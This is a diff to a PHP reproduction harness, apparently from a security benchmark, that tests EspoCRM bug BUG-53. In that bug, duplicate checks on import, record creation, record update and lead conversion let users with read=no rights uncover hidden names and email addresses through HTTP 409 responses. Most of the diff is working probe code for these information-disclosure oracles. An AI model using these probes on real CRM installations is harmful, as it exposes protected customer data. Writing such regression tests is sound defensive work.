@@ -29,6 +29,7 @@
 
 declare(strict_types=1);
 
+use Espo\Classes\DuplicateWhereBuilders\Name as DuplicateWhereBuilderName;
 use Espo\Classes\Jobs\AuthTokenControl;
 use Espo\Classes\Jobs\SendEmailNotifications;
 use Espo\Classes\Jobs\SendScheduledEmails;
@@ -146,6 +147,7 @@ use Espo\Entities\Export as ExportEntity;
 use Espo\Entities\ExternalAccount;
 use Espo\Entities\GroupEmailFolder;
 use Espo\Entities\Import as ImportEntity;
+use Espo\Entities\ImportEntity as ImportEntityEntity;
 use Espo\Entities\ImportError;
 use Espo\Entities\InboundEmail;
 use Espo\Entities\Integration;
@@ -550,7 +552,10 @@ const BUG_SOURCE_FILES = [
     BUG_52_ID => 'application/Espo/Tools/DataPrivacy/Erasor.php:78-115,177-186',
     BUG_53_ID => 'application/Espo/Core/Duplicate/Finder.php:60-166; '
         . 'application/Espo/Classes/DuplicateWhereBuilders/General.php:50-274; '
-        . 'application/Espo/Modules/Crm/Tools/Lead/ConvertService.php:85-121,570-624',
+        . 'application/Espo/Classes/DuplicateWhereBuilders/Name.php:42-55; '
+        . 'application/Espo/Modules/Crm/Tools/Lead/ConvertService.php:85-121,570-624; '
+        . 'application/Espo/Tools/Import/Import.php:94-120,427,560-566; '
+        . 'application/Espo/Tools/Import/Jobs/RunIdle.php:51-79',
 ];
 
 /**
@@ -20607,19 +20612,26 @@ function runBug52DataPrivacyErasorCompositeFieldEditAclBypass(
 /**
  * BUG-53:
  *   Duplicate checking has three coupled ACL/information-disclosure vulnerabilities on default metadata:
- *   - Vector A (`Core\Duplicate\Finder::checkByWhere()` L90-111): omits `withStrictAccessControl()`, so
- *     Import duplicate detection acts as a cross-tenant existence oracle over unreadable Contacts (email & name).
- *   - Vector B (`Classes\DuplicateWhereBuilders\General` L50-274): omits field-level `ACTION_READ` checks, so
- *     `POST /Contact` (`emailAddress`, `emailAddressData`, `name`) and `POST /Account` (`name` VARCHAR) let a
- *     user with `read=no, edit=yes` probe hidden field values via HTTP 409 `DuplicateConflict`.
+ *   - Vector A (`Core\Duplicate\Finder::checkByWhere()` L90-111, `Tools\Import\Import` L94-120/427/564,
+ *     `Tools\Import\Jobs\RunIdle` L51-79): omits `withStrictAccessControl()` on synchronous HTTP Import (VA1/VA2),
+ *     AND in background/cron `RunIdle` `Import::setUser()` never rebinds `$recordServiceContainer` (which stays
+ *     bound to `system`), leaving idle Import exploitable for BOTH cross-tenant (VA3a) and `read=no` field (VA3b)
+ *     duplicate oracles even after `Finder` & `General` are patched.
+ *   - Vector B (`Classes\DuplicateWhereBuilders\General` L50-274 & `Name` L42-55): omit field-level `ACTION_READ`
+ *     checks, so `POST /Contact` (`emailAddress`, `emailAddressData`, `name`, VB1a/VB1b/VB2), `POST /Account`
+ *     (`name` VARCHAR, VB3), `DuplicateWhereBuilders\Name` (VB4), and `PUT /Contact` `updateDuplicateCheck` (VB5)
+ *     let a user with `read=no, edit=yes` probe hidden field values via HTTP 409 `DuplicateConflict` (while valid
+ *     fixes must preserve write-only persistence and redact output).
  *   - Vector C (`Modules\Crm\Tools\Lead\ConvertService::processDuplicateCheck()` L89-91, 570-624):
  *     (C1a) runs BEFORE `ACTION_CREATE` checks on both Account-only and Contact-only conversions so a user with
  *           `Account/Contact create=no` triggers HTTP 409 and exfiltrates plaintext `read=no, edit=no` names;
  *     (C1b) even when `create=yes`, omits `prepareEntityForOutput()` and echoes raw `'name' => $e->getName()`
  *           in HTTP 409 JSON for `read=no, edit=no` `Account.name` / `Contact.name` (while valid fixes must
  *           still return both duplicate IDs with redacted/null names);
- *     (C2)  uses raw `$entity->set()` without `filterCreateInput()`, allowing Role-UI-default `read=no, edit=no`
- *           `emailAddress` values to act as a duplicate oracle during Lead conversion.
+ *     (C2a) uses raw `$entity->set()` without `filterCreateInput()`, so `read=yes, edit=no` `emailAddress` values
+ *           still trigger HTTP 409 duplicate matching (unconfounded with `General`'s `ACTION_READ` fix);
+ *     (C2b) raw `$entity->set()` accepts client-supplied `'id' => $targetId` before `findDuplicates()`, letting
+ *           `Finder::findByWhere()` exclude `id != $targetId` and silently suppress HTTP 409 duplicate detection.
  *
  * @return array<string, mixed>
  */
@@ -20632,13 +20644,27 @@ function runBug53DuplicateCheckAclBypassAndReadNoExfil(
 
     /** @var EntityManager $em */
     $em = $setupApp->getContainer()->getByClass(EntityManager::class);
+    /** @var Metadata $rootMetadata */
+    $rootMetadata = $setupApp->getContainer()->getByClass(Metadata::class);
+    /** @var DataManager $rootDataManager */
+    $rootDataManager = $setupApp->getContainer()->getByClass(DataManager::class);
+    $contactRecordDefsPath = 'custom/Espo/Custom/Resources/metadata/recordDefs/Contact.json';
+    $contactRecordDefsExisted = is_file($contactRecordDefsPath);
+    $contactRecordDefsOriginalBytes = $contactRecordDefsExisted ? file_get_contents($contactRecordDefsPath) : null;
+    $taskRecordDefsPath = 'custom/Espo/Custom/Resources/metadata/recordDefs/Task.json';
+    $taskRecordDefsExisted = is_file($taskRecordDefsPath);
+    $taskRecordDefsOriginalBytes = $taskRecordDefsExisted ? file_get_contents($taskRecordDefsPath) : null;
 
+    /** @var list<string> $createdJobIds */
+    $createdJobIds = [];
     /** @var list<string> $createdImportIds */
     $createdImportIds = [];
     /** @var list<string> $createdAttachmentIds */
     $createdAttachmentIds = [];
     /** @var list<string> $createdLeadIds */
     $createdLeadIds = [];
+    /** @var list<string> $createdTaskIds */
+    $createdTaskIds = [];
     /** @var list<string> $createdContactIds */
     $createdContactIds = [];
     /** @var list<string> $createdAccountIds */
@@ -20647,6 +20673,14 @@ function runBug53DuplicateCheckAclBypassAndReadNoExfil(
     $createdUserIds = [];
 
     try {
+        // Temporarily enable Contact.updateDuplicateCheck (PB5/VB5) and wire Task to DuplicateWhereBuilders\Name
+        // (PB4/VB4, exercising real Record\Service -> Core\Duplicate\Finder -> Name without DDL or false-red on
+        // central Finder fixes). Both custom metadata overrides are restored unconditionally in finally.
+        $rootMetadata->set('recordDefs', Contact::ENTITY_TYPE, ['updateDuplicateCheck' => true]);
+        $rootMetadata->set('recordDefs', Task::ENTITY_TYPE, ['duplicateWhereBuilderClassName' => DuplicateWhereBuilderName::class]);
+        $rootMetadata->save();
+        $rootDataManager->clearCache();
+        $rootMetadata->init();
         // 1. Seed users & roles (strictly disjoint actors per vector + victim + authorized control).
         $victimUser = reproCreateRegularUserWithRole(
             $setupApp,
@@ -20687,6 +20721,12 @@ function runBug53DuplicateCheckAclBypassAndReadNoExfil(
                     Table::ACTION_EDIT => Table::LEVEL_ALL,
                     Table::ACTION_DELETE => Table::LEVEL_NO,
                 ],
+                Task::ENTITY_TYPE => [
+                    Table::ACTION_CREATE => Table::LEVEL_YES,
+                    Table::ACTION_READ => Table::LEVEL_ALL,
+                    Table::ACTION_EDIT => Table::LEVEL_ALL,
+                    Table::ACTION_DELETE => Table::LEVEL_NO,
+                ],
             ],
             [
                 'assignmentPermission' => Table::LEVEL_ALL,
@@ -20718,6 +20758,7 @@ function runBug53DuplicateCheckAclBypassAndReadNoExfil(
             'repro_bug53_actor_b1',
             $password,
             [
+                ImportEntity::ENTITY_TYPE => true,
                 Contact::ENTITY_TYPE => [
                     Table::ACTION_CREATE => Table::LEVEL_YES,
                     Table::ACTION_READ => Table::LEVEL_ALL,
@@ -20774,10 +20815,22 @@ function runBug53DuplicateCheckAclBypassAndReadNoExfil(
                     Table::ACTION_EDIT => Table::LEVEL_ALL,
                     Table::ACTION_DELETE => Table::LEVEL_NO,
                 ],
+                Task::ENTITY_TYPE => [
+                    Table::ACTION_CREATE => Table::LEVEL_YES,
+                    Table::ACTION_READ => Table::LEVEL_ALL,
+                    Table::ACTION_EDIT => Table::LEVEL_ALL,
+                    Table::ACTION_DELETE => Table::LEVEL_NO,
+                ],
             ],
             [
                 Role::FIELD_FIELD_DATA => (object) [
                     Account::ENTITY_TYPE => (object) [
+                        'name' => (object) [
+                            Table::ACTION_READ => Table::LEVEL_NO,
+                            Table::ACTION_EDIT => Table::LEVEL_YES,
+                        ],
+                    ],
+                    Task::ENTITY_TYPE => (object) [
                         'name' => (object) [
                             Table::ACTION_READ => Table::LEVEL_NO,
                             Table::ACTION_EDIT => Table::LEVEL_YES,
@@ -20902,13 +20955,13 @@ function runBug53DuplicateCheckAclBypassAndReadNoExfil(
                 Role::FIELD_FIELD_DATA => (object) [
                     Account::ENTITY_TYPE => (object) [
                         'emailAddress' => (object) [
-                            Table::ACTION_READ => Table::LEVEL_NO,
+                            Table::ACTION_READ => Table::LEVEL_YES,
                             Table::ACTION_EDIT => Table::LEVEL_NO,
                         ],
                     ],
                     Contact::ENTITY_TYPE => (object) [
                         'emailAddress' => (object) [
-                            Table::ACTION_READ => Table::LEVEL_NO,
+                            Table::ACTION_READ => Table::LEVEL_YES,
                             Table::ACTION_EDIT => Table::LEVEL_NO,
                         ],
                     ],
@@ -20989,6 +21042,20 @@ function runBug53DuplicateCheckAclBypassAndReadNoExfil(
         ]);
         $createdContactIds[] = $secretContactC2->getId();
 
+        $secretTaskB4Name = 'BUG53 Secret NameBuilder Task B4';
+        $targetTaskB4 = $em->createEntity(Task::ENTITY_TYPE, [
+            'name' => $secretTaskB4Name,
+            'assignedUserId' => $authUser->getId(),
+        ]);
+        $createdTaskIds[] = $targetTaskB4->getId();
+
+        $updateProbeContactB1 = $em->createEntity(Contact::ENTITY_TYPE, [
+            'firstName' => 'Bug53UpdProbeB1First',
+            'lastName' => 'Bug53UpdProbeB1Last',
+            'emailAddress' => 'bug53-upd-probe-orig@example.test',
+        ]);
+        $createdContactIds[] = $updateProbeContactB1->getId();
+
         $makeLead = static function (string $lastName) use ($em, &$createdLeadIds): Lead {
             /** @var Lead $lead */
             $lead = $em->createEntity(Lead::ENTITY_TYPE, [
@@ -21004,7 +21071,8 @@ function runBug53DuplicateCheckAclBypassAndReadNoExfil(
         $leadC1aAccount = $makeLead('ProbeC1aAccount');
         $leadC1aContact = $makeLead('ProbeC1aContact');
         $leadC1b = $makeLead('ProbeC1b');
-        $leadC2 = $makeLead('ProbeC2');
+        $leadC2 = $makeLead('ProbeC2a');
+        $leadC2b = $makeLead('ProbeC2b');
 
         // 3. Boot isolated authenticated Applications per actor.
         $authApp = reproBootAuthenticatedApp($applicationParams, 'repro_bug53_auth', $password);
@@ -21020,6 +21088,8 @@ function runBug53DuplicateCheckAclBypassAndReadNoExfil(
         $actorAAcl = $actorAApp->getContainer()->getByClass(Acl::class);
         /** @var Acl $c1aAcl */
         $c1aAcl = $actorC1aApp->getContainer()->getByClass(Acl::class);
+        /** @var Acl $c2Acl */
+        $c2Acl = $actorC2App->getContainer()->getByClass(Acl::class);
         /** @var ServiceContainer $authSvcContainer */
         $authSvcContainer = $authApp->getContainer()->getByClass(ServiceContainer::class);
         /** @var ServiceContainer $b1SvcContainer */
@@ -21037,13 +21107,16 @@ function runBug53DuplicateCheckAclBypassAndReadNoExfil(
 
         $authContactSvc = $authSvcContainer->get(Contact::ENTITY_TYPE);
         $authAccountSvc = $authSvcContainer->get(Account::ENTITY_TYPE);
+        $authTaskSvc = $authSvcContainer->get(Task::ENTITY_TYPE);
         $b1ContactSvc = $b1SvcContainer->get(Contact::ENTITY_TYPE);
         $b2ContactSvc = $b2SvcContainer->get(Contact::ENTITY_TYPE);
         $b3AccountSvc = $b3SvcContainer->get(Account::ENTITY_TYPE);
+        $b3TaskSvc = $b3SvcContainer->get(Task::ENTITY_TYPE);
 
         $b1ReadTarget = $b1ContactSvc->read($targetContactB1a->getId(), ReadParams::create());
         $b2ReadTarget = $b2ContactSvc->read($targetContactB2->getId(), ReadParams::create());
         $b3ReadTarget = $b3AccountSvc->read($targetAccountB3->getId(), ReadParams::create());
+        $b3ReadTaskTarget = $b3TaskSvc->read($targetTaskB4->getId(), ReadParams::create());
         $c1aReadAcct = $c1aSvcContainer->get(Account::ENTITY_TYPE)->read($secretAccountC->getId(), ReadParams::create());
         $c1aReadContact = $c1aSvcContainer->get(Contact::ENTITY_TYPE)->read($secretContactC->getId(), ReadParams::create());
         $c1bReadAcct = $c1bSvcContainer->get(Account::ENTITY_TYPE)->read($secretAccountC->getId(), ReadParams::create());
@@ -21060,18 +21133,41 @@ function runBug53DuplicateCheckAclBypassAndReadNoExfil(
             && $b2ReadTarget->get('firstName') === null
             && $b2ReadTarget->get('lastName') === null
             && $b3ReadTarget->get('name') === null
+            && $b3ReadTaskTarget->get('name') === null
             && $c1aReadAcct->get('name') === null
             && $c1aReadContact->get('name') === null
             && $c1bReadAcct->get('name') === null
             && $c1bReadContact->get('name') === null
-            && $c2ReadAcct->get('emailAddress') === null
-            && $c2ReadContact->get('emailAddress') === null;
+            && $c2ReadAcct->get('emailAddress') === 'bug53-secret-acct-c2@example.test'
+            && $c2ReadContact->get('emailAddress') === 'bug53-secret-contact-c2@example.test'
+            && in_array('emailAddress', $c2Acl->getScopeForbiddenAttributeList(Account::ENTITY_TYPE, Table::ACTION_EDIT), true)
+            && in_array('emailAddress', $c2Acl->getScopeForbiddenAttributeList(Contact::ENTITY_TYPE, Table::ACTION_EDIT), true);
 
-        // 4. Vector A: Import Finder::checkByWhere() cross-tenant duplicate oracle.
+        // 4. Vector A: Import Finder::checkByWhere() synchronous HTTP (VA1/VA2) + idle/cron RunIdle (VA3a/VA3b).
         /** @var EntityManager $actorAEm */
         $actorAEm = $actorAApp->getContainer()->getByClass(EntityManager::class);
         /** @var User $actorAUser */
         $actorAUser = $actorAApp->getContainer()->getByClass(User::class);
+
+        // Soft-delete Contacts created by an import probe immediately after inspection so an earlier probe
+        // (e.g., VA1 creating an actorA-owned Contact with victim's email) can NEVER contaminate VA3a on fixed builds.
+        $purgeImportedContacts = static function (?string $importId) use ($em): void {
+            if (!is_string($importId) || $importId === '') {
+                return;
+            }
+            $ieRows = $em->getRDBRepositoryByClass(ImportEntityEntity::class)
+                ->where(['importId' => $importId])
+                ->find();
+            foreach ($ieRows as $ieRow) {
+                $eid = $ieRow->get('entityId');
+                if (is_string($eid) && $eid !== '') {
+                    $c = $em->getRDBRepositoryByClass(Contact::class)->getById($eid);
+                    if ($c !== null) {
+                        $em->removeEntity($c);
+                    }
+                }
+            }
+        };
 
         $runImportProbe = static function (string $csvName, string $csvBody) use (
             $actorAApp,
@@ -21109,6 +21205,7 @@ function runBug53DuplicateCheckAclBypassAndReadNoExfil(
         $paControlOk = $resPA->getCountCreated() === 1
             && $resPA->getCountError() === 0
             && $resPA->getCountDuplicate() === 1;
+        $purgeImportedContacts($resPA->getId());
 
         $resVA1 = $runImportProbe(
             'bug53-va1.csv',
@@ -21116,6 +21213,7 @@ function runBug53DuplicateCheckAclBypassAndReadNoExfil(
         );
         $va1ImportClean = $resVA1->getCountCreated() === 1 && $resVA1->getCountError() === 0;
         $va1Bypassed = $resVA1->getCountDuplicate() > 0;
+        $purgeImportedContacts($resVA1->getId());
 
         $resVA2 = $runImportProbe(
             'bug53-va2.csv',
@@ -21123,8 +21221,190 @@ function runBug53DuplicateCheckAclBypassAndReadNoExfil(
         );
         $va2ImportClean = $resVA2->getCountCreated() === 1 && $resVA2->getCountError() === 0;
         $va2Bypassed = $resVA2->getCountDuplicate() > 0;
+        $purgeImportedContacts($resVA2->getId());
 
-        // 5. Vector B: POST /Contact read=no field oracle via DuplicateWhereBuilders\General.
+        /**
+         * Schedules an idle Import as `$actorApp`, then executes the queued `Import\Jobs\RunIdle` job
+         * via `JobRunner` inside a fresh `setupSystemUser()` cron `Application` — reproducing the real
+         * background-job container where `Import::setUser()` fails to rebind `$recordServiceContainer`.
+         *
+         * @param array<string, mixed> $defaultValues
+         * @return array{
+         *     importId: string,
+         *     jobSuccess: bool,
+         *     importComplete: bool,
+         *     created: int,
+         *     duplicate: int,
+         *     error: int,
+         *     entityIds: list<string>,
+         * }
+         */
+        $runIdleImportProbe = static function (
+            Application $actorApp,
+            string $csvName,
+            string $csvBody,
+            array $defaultValues = [],
+        ) use (
+            $applicationParams,
+            $em,
+            &$createdImportIds,
+            &$createdAttachmentIds,
+            &$createdJobIds,
+            &$createdContactIds,
+        ): array {
+            /** @var EntityManager $actorEm */
+            $actorEm = $actorApp->getContainer()->getByClass(EntityManager::class);
+            /** @var User $actorUser */
+            $actorUser = $actorApp->getContainer()->getByClass(User::class);
+
+            $att = reproCreateCsvAttachment($actorEm, $csvName, $csvBody);
+            $createdAttachmentIds[] = $att->getId();
+
+            $params = ImportParams::create()
+                ->withAction(ImportParams::ACTION_CREATE)
+                ->withHeaderRow(true)
+                ->withSkipDuplicateChecking(false)
+                ->withIdleMode(true);
+            if ($defaultValues !== []) {
+                $params = $params->withDefaultValues($defaultValues);
+            }
+
+            $scheduleRes = $actorApp->getInjectableFactory()->create(ImportTool::class)
+                ->setUser($actorUser)
+                ->setEntityType(Contact::ENTITY_TYPE)
+                ->setAttributeList(['firstName', 'lastName', 'emailAddress'])
+                ->setAttachmentId($att->getId())
+                ->setParams($params)
+                ->run();
+
+            $importId = $scheduleRes->getId();
+            if (!is_string($importId) || $importId === '') {
+                throw new RuntimeException("BUG-53 VA3 setup failed: idle import returned empty importId for {$csvName}.");
+            }
+            $createdImportIds[] = $importId;
+
+            $jobId = '';
+            $pendingJobs = $em->getRDBRepositoryByClass(JobEntity::class)
+                ->where([
+                    'className' => ImportRunIdleJob::class,
+                    'status' => JobStatus::PENDING,
+                ])
+                ->order('number', 'DESC')
+                ->find();
+            foreach ($pendingJobs as $job) {
+                $jobData = $job->getData();
+                if (is_object($jobData) && isset($jobData->importId) && is_scalar($jobData->importId) && (string) $jobData->importId === $importId) {
+                    $jobId = $job->getId();
+                    break;
+                }
+            }
+            if ($jobId === '') {
+                throw new RuntimeException("BUG-53 VA3 setup failed: no pending RunIdle job queued for import {$importId}.");
+            }
+            $createdJobIds[] = $jobId;
+
+            $cronApp = new Application($applicationParams);
+            $cronApp->setupSystemUser();
+            /** @var EntityManager $cronEm */
+            $cronEm = $cronApp->getContainer()->getByClass(EntityManager::class);
+            /** @var ?JobEntity $jobEntity */
+            $jobEntity = $cronEm->getRDBRepositoryByClass(JobEntity::class)->getById($jobId);
+            if ($jobEntity === null) {
+                throw new RuntimeException("BUG-53 VA3 setup failed: queued RunIdle job {$jobId} not found.");
+            }
+
+            $cronApp->getInjectableFactory()->create(JobRunner::class)->runThrowingException($jobEntity);
+
+            /** @var ?JobEntity $jobAfter */
+            $jobAfter = $cronEm->getRDBRepositoryByClass(JobEntity::class)->getById($jobId);
+            $jobSuccess = $jobAfter !== null && $jobAfter->getStatus() === JobStatus::SUCCESS;
+
+            /** @var ?ImportEntity $importAfter */
+            $importAfter = $em->getRDBRepositoryByClass(ImportEntity::class)->getById($importId);
+            $importComplete = $importAfter !== null && $importAfter->getStatus() === ImportEntity::STATUS_COMPLETE;
+
+            $ieRows = $em->getRDBRepositoryByClass(ImportEntityEntity::class)
+                ->where(['importId' => $importId])
+                ->find();
+            $countCreated = 0;
+            $countDuplicate = 0;
+            /** @var list<string> $entityIds */
+            $entityIds = [];
+            foreach ($ieRows as $ieRow) {
+                if ((bool) $ieRow->get('isImported')) {
+                    $countCreated++;
+                }
+                if ((bool) $ieRow->get('isDuplicate')) {
+                    $countDuplicate++;
+                }
+                $eid = $ieRow->get('entityId');
+                if (is_string($eid) && $eid !== '') {
+                    $entityIds[] = $eid;
+                    $createdContactIds[] = $eid;
+                }
+            }
+
+            $countError = $em->getRDBRepositoryByClass(ImportError::class)
+                ->where(['importId' => $importId])
+                ->count();
+
+            return [
+                'importId' => $importId,
+                'jobSuccess' => $jobSuccess,
+                'importComplete' => $importComplete,
+                'created' => $countCreated,
+                'duplicate' => $countDuplicate,
+                'error' => $countError,
+                'entityIds' => $entityIds,
+            ];
+        };
+
+        $resVA3aCtrl = $runIdleImportProbe(
+            $actorAApp,
+            'bug53-va3a-ctrl.csv',
+            "firstName,lastName,emailAddress\nBug53IdleCtrlA,UniqueIdleCtrlA,bug53-own-ctrl-a@example.test\n",
+            ['assignedUserId' => $actorAUser->getId()],
+        );
+        $va3aControlOk = $resVA3aCtrl['jobSuccess']
+            && $resVA3aCtrl['importComplete']
+            && $resVA3aCtrl['created'] === 1
+            && $resVA3aCtrl['error'] === 0
+            && $resVA3aCtrl['duplicate'] === 1;
+        $purgeImportedContacts($resVA3aCtrl['importId']);
+
+        $resVA3a = $runIdleImportProbe(
+            $actorAApp,
+            'bug53-va3a.csv',
+            "firstName,lastName,emailAddress\nBug53IdleProbeA,UniqueIdleA,bug53-secret-victim-a@example.test\n",
+            ['assignedUserId' => $actorAUser->getId()],
+        );
+        $va3aImportClean = $resVA3a['jobSuccess']
+            && $resVA3a['importComplete']
+            && $resVA3a['created'] === 1
+            && $resVA3a['error'] === 0;
+        $va3aBypassed = $resVA3a['duplicate'] > 0;
+        $purgeImportedContacts($resVA3a['importId']);
+
+        $resVA3b = $runIdleImportProbe(
+            $actorB1App,
+            'bug53-va3b.csv',
+            "firstName,lastName,emailAddress\nBug53IdleProbeB1,UniqueIdleB1,bug53-secret-b1a@example.test\n",
+        );
+        $reloadedB1Idle = $resVA3b['entityIds'] !== []
+            ? $em->getRDBRepositoryByClass(Contact::class)->getById($resVA3b['entityIds'][0])
+            : null;
+        $va3bPersistedEmail = $reloadedB1Idle !== null
+            && $reloadedB1Idle->get('emailAddress') === 'bug53-secret-b1a@example.test';
+        $va3bImportClean = $resVA3b['jobSuccess']
+            && $resVA3b['importComplete']
+            && $resVA3b['created'] === 1
+            && $resVA3b['error'] === 0
+            && $va3bPersistedEmail;
+        $va3bBypassed = $resVA3b['duplicate'] > 0;
+        $purgeImportedContacts($resVA3b['importId']);
+
+        // 5. Vector B: POST /Contact & /Account read=no field oracle via DuplicateWhereBuilders\General & Name,
+        //    plus Contact updateDuplicateCheck (PB5/VB5) & write-only DB persistence checks.
         $pb1ControlOk = false;
         try {
             $createdPb1 = $b1ContactSvc->create(
@@ -21134,9 +21414,11 @@ function runBug53DuplicateCheckAclBypassAndReadNoExfil(
                 ],
                 CreateParams::create(),
             );
-            $createdContactIds[] = $createdPb1->getId();
+            $createdContactIds[] = $createdPb1->getEntity()->getId();
         } catch (Conflict $e) {
-            $pb1ControlOk = str_contains((string) ($e->getBody() ?? ''), $targetContactB1a->getId());
+            $pb1Body = (string) ($e->getBody() ?? '');
+            $pb1ControlOk = str_contains($pb1Body, $targetContactB1a->getId())
+                && !str_contains($pb1Body, 'bug53-secret-b1a@example.test');
         }
 
         $pb2ControlOk = false;
@@ -21149,7 +21431,7 @@ function runBug53DuplicateCheckAclBypassAndReadNoExfil(
                 ],
                 CreateParams::create(),
             );
-            $createdContactIds[] = $createdPb2->getId();
+            $createdContactIds[] = $createdPb2->getEntity()->getId();
         } catch (Conflict $e) {
             $pb2ControlOk = str_contains((string) ($e->getBody() ?? ''), $targetContactB1a->getId());
         }
@@ -21162,26 +21444,97 @@ function runBug53DuplicateCheckAclBypassAndReadNoExfil(
                 ],
                 CreateParams::create(),
             );
-            $createdAccountIds[] = $createdPb3->getId();
+            $createdAccountIds[] = $createdPb3->getEntity()->getId();
         } catch (Conflict $e) {
             $pb3ControlOk = str_contains((string) ($e->getBody() ?? ''), $targetAccountB3->getId());
         }
 
+        // PB4: Authorized Task::create() hitting DuplicateWhereBuilders\Name through real Record\Service -> Finder.
+        $pb4ControlOk = false;
+        try {
+            $createdPb4 = $authTaskSvc->create(
+                (object) [
+                    'name' => $secretTaskB4Name,
+                    'assignedUserId' => $authUser->getId(),
+                ],
+                CreateParams::create(),
+            );
+            $createdTaskIds[] = $createdPb4->getEntity()->getId();
+        } catch (Conflict $e) {
+            $pb4ControlOk = str_contains((string) ($e->getBody() ?? ''), $targetTaskB4->getId());
+        }
+
+        // PB5: Authorized Contact::update() with Contact.updateDuplicateCheck = true (run BEFORE VB1a so
+        // $targetContactB1a is guaranteed to be the sole matching Contact regardless of Finder::LIMIT).
+        $pb5ControlOk = false;
+        try {
+            $authContactSvc->update(
+                $updateProbeContactB1->getId(),
+                (object) ['emailAddress' => 'bug53-secret-b1a@example.test'],
+                UpdateParams::create(),
+            );
+        } catch (Conflict $e) {
+            $pb5Body = (string) ($e->getBody() ?? '');
+            $reloadedAfterPb5 = $em->getRDBRepositoryByClass(Contact::class)->getById($updateProbeContactB1->getId());
+            $pb5ControlOk = str_contains($pb5Body, $targetContactB1a->getId())
+                && $reloadedAfterPb5 !== null
+                && $reloadedAfterPb5->get('emailAddress') === 'bug53-upd-probe-orig@example.test';
+        }
+
+        /**
+         * @param \Espo\Core\Record\Service<Entity> $svc
+         * @param callable(string): void $trackCreatedId
+         * @param array<string, mixed> $expectedDbValues
+         * @param list<string> $expectedRedactedAttrs
+         * @return array{
+         *     threwConflict: bool,
+         *     threwForbidden: bool,
+         *     createdDistinct: bool,
+         *     outputRedacted: ?bool,
+         *     writePersisted: ?bool,
+         *     bodyLeakedTarget: bool,
+         *     bypassed: bool,
+         *     validOutcome: bool,
+         * }
+         */
         $runCreateOracleProbe = static function (
             \Espo\Core\Record\Service $svc,
+            string $entityType,
             stdClass $payload,
             string $targetId,
             callable $trackCreatedId,
-        ): array {
+            array $expectedDbValues,
+            array $expectedRedactedAttrs,
+        ) use ($em): array {
             $threwConflict = false;
             $threwForbidden = false;
             $createdDistinct = false;
+            $outputRedacted = null;
+            $writePersisted = null;
             $bodyLeakedTarget = false;
             try {
                 $created = $svc->create($payload, CreateParams::create());
-                $createdId = $created->getId();
+                $createdEntity = $created->getEntity();
+                $createdId = $createdEntity->getId();
                 $trackCreatedId($createdId);
                 $createdDistinct = $createdId !== '' && $createdId !== $targetId;
+
+                $outputRedacted = true;
+                foreach ($expectedRedactedAttrs as $redactedAttr) {
+                    if ($createdEntity->get($redactedAttr) !== null) {
+                        $outputRedacted = false;
+                    }
+                }
+
+                $reloaded = $createdId !== '' ? $em->getRDBRepository($entityType)->getById($createdId) : null;
+                $writePersisted = $reloaded !== null;
+                if ($reloaded !== null) {
+                    foreach ($expectedDbValues as $attr => $expectedVal) {
+                        if ($reloaded->get($attr) !== $expectedVal) {
+                            $writePersisted = false;
+                        }
+                    }
+                }
             } catch (Conflict $e) {
                 $threwConflict = true;
                 $bodyLeakedTarget = str_contains((string) ($e->getBody() ?? ''), $targetId);
@@ -21194,9 +21547,11 @@ function runBug53DuplicateCheckAclBypassAndReadNoExfil(
                 'threwConflict' => $threwConflict,
                 'threwForbidden' => $threwForbidden,
                 'createdDistinct' => $createdDistinct,
+                'outputRedacted' => $outputRedacted,
+                'writePersisted' => $writePersisted,
                 'bodyLeakedTarget' => $bodyLeakedTarget,
                 'bypassed' => $threwConflict || $bodyLeakedTarget,
-                'validOutcome' => $threwConflict || $createdDistinct,
+                'validOutcome' => $threwConflict || ($createdDistinct && $outputRedacted === true && $writePersisted === true),
             ];
         };
 
@@ -21210,9 +21565,15 @@ function runBug53DuplicateCheckAclBypassAndReadNoExfil(
                 $createdAccountIds[] = $id;
             }
         };
+        $trackTaskId = static function (string $id) use (&$createdTaskIds): void {
+            if ($id !== '') {
+                $createdTaskIds[] = $id;
+            }
+        };
 
         $vb1a = $runCreateOracleProbe(
             $b1ContactSvc,
+            Contact::ENTITY_TYPE,
             (object) [
                 'firstName' => 'Bug53ProbeB1a',
                 'lastName' => 'UniqueB1a',
@@ -21220,9 +21581,12 @@ function runBug53DuplicateCheckAclBypassAndReadNoExfil(
             ],
             $targetContactB1a->getId(),
             $trackContactId,
+            ['emailAddress' => 'bug53-secret-b1a@example.test'],
+            ['emailAddress', 'emailAddressData'],
         );
         $vb1b = $runCreateOracleProbe(
             $b1ContactSvc,
+            Contact::ENTITY_TYPE,
             (object) [
                 'firstName' => 'Bug53ProbeB1b',
                 'lastName' => 'UniqueB1b',
@@ -21235,24 +21599,80 @@ function runBug53DuplicateCheckAclBypassAndReadNoExfil(
             ],
             $targetContactB1b->getId(),
             $trackContactId,
+            ['emailAddress' => 'bug53-secret-b1b@example.test'],
+            ['emailAddress', 'emailAddressData'],
         );
         $vb2 = $runCreateOracleProbe(
             $b2ContactSvc,
+            Contact::ENTITY_TYPE,
             (object) [
                 'firstName' => 'Bug53SecretFirstB2',
                 'lastName' => 'Bug53SecretLastB2',
             ],
             $targetContactB2->getId(),
             $trackContactId,
+            ['firstName' => 'Bug53SecretFirstB2', 'lastName' => 'Bug53SecretLastB2'],
+            ['name', 'firstName', 'lastName'],
         );
         $vb3 = $runCreateOracleProbe(
             $b3AccountSvc,
+            Account::ENTITY_TYPE,
             (object) [
                 'name' => $secretAcctB3Name,
             ],
             $targetAccountB3->getId(),
             $trackAccountId,
+            ['name' => $secretAcctB3Name],
+            ['name'],
         );
+
+        // VB4: Real Record\Service::create() -> Core\Duplicate\Finder -> DuplicateWhereBuilders\Name on Task
+        // (avoids false-red when core fixes Vector B centrally in Core\Duplicate\Finder::getWhere(), while still
+        // catching General-only partial fixes AND validating write-only DB persistence + output redaction).
+        $vb4 = $runCreateOracleProbe(
+            $b3TaskSvc,
+            Task::ENTITY_TYPE,
+            (object) [
+                'name' => $secretTaskB4Name,
+                'assignedUserId' => $actorB3->getId(),
+            ],
+            $targetTaskB4->getId(),
+            $trackTaskId,
+            ['name' => $secretTaskB4Name],
+            ['name'],
+        );
+
+        // VB5: Record\Service::update() with Contact.updateDuplicateCheck = true for actorB1 (emailAddress read=no, edit=yes).
+
+        $vb5ThrewConflict = false;
+        $vb5ThrewForbidden = false;
+        $vb5Updated = false;
+        $vb5OutputRedacted = null;
+        $vb5WritePersisted = null;
+        $vb5BodyLeakedTarget = false;
+        try {
+            $updResult = $b1ContactSvc->update(
+                $updateProbeContactB1->getId(),
+                (object) ['emailAddress' => 'bug53-secret-b1a@example.test'],
+                UpdateParams::create(),
+            );
+            $vb5Updated = true;
